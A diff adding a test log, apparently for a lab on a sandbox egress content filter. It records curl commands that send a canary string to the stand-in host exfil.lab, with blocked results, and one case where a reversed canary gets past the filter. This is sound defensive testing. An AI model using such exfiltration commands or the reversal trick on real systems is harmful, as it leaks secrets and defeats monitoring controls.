@@ -1,0 +1,54 @@
+canary: LOGIX_CANARY_c39bcb40bff0bcdf
+# Cấu hình: submission/2A202603901/srt-content-filter.json (allowedDomains=[exfil.lab], mitmProxy -> egress/content_proxy.py). exfil.lab ĐÃ được allowlist.
+
+## A. request sạch (kỳ vọng 200, listener nhận)
+$ srt --settings submission/2A202603901/srt-content-filter.json -- curl -sS -i --max-time 8 -X POST -d ping http://exfil.lab:8099/collect
+HTTP/1.1 200 OK
+server: BaseHTTP/0.6 Python/3.13.9
+date: Thu, 10 Dec 2026 15:45:01 GMT
+content-length: 0
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+## B. canary nguyên văn trong body (kỳ vọng 403 blocked-by-content)
+$ srt --settings submission/2A202603901/srt-content-filter.json -- curl -sS -i --max-time 8 -X POST -d LOGIX_CANARY_c39bcb40bff0bcdf http://exfil.lab:8099/collect
+HTTP/1.1 403 Forbidden
+content-length: 26
+x-proxy-error: blocked-by-content
+Date: Thu, 10 Dec 2026 15:45:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+blocked by content filter
+
+## C. canary base64 trong body (kỳ vọng 403)
+$ srt --settings submission/2A202603901/srt-content-filter.json -- curl -sS -i --max-time 8 -X POST -d TE9HSVhfQ0FOQVJZX2MzOWJjYjQwYmZmMGJjZGY= http://exfil.lab:8099/collect
+HTTP/1.1 403 Forbidden
+content-length: 26
+x-proxy-error: blocked-by-content
+Date: Thu, 10 Dec 2026 15:45:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+blocked by content filter
+
+## D. canary trong query string (kỳ vọng 403)
+$ srt --settings submission/2A202603901/srt-content-filter.json -- curl -sS -i --max-time 8 http://exfil.lab:8099/collect?k=LOGIX_CANARY_c39bcb40bff0bcdf
+HTTP/1.1 403 Forbidden
+content-length: 26
+x-proxy-error: blocked-by-content
+Date: Thu, 10 Dec 2026 15:45:01 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+blocked by content filter
+
+## E. canary bị đảo ngược (GIỚI HẠN: dự kiến lọt)
+$ srt --settings submission/2A202603901/srt-content-filter.json -- curl -sS -i --max-time 8 -X POST -d fdcb0ffb04bcb93c_YRANAC_XIGOL http://exfil.lab:8099/collect
+HTTP/1.1 200 OK
+server: BaseHTTP/0.6 Python/3.13.9
+date: Thu, 10 Dec 2026 15:45:02 GMT
+content-length: 0
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+## F. exfil_probe() gốc của lab, chạy trong srt với cấu hình lọc nội dung
+$ srt --settings submission/2A202603901/srt-content-filter.json -- python3 -c 'from probes import exfil_probe; print(exfil_probe(CANARY))'
+blocked
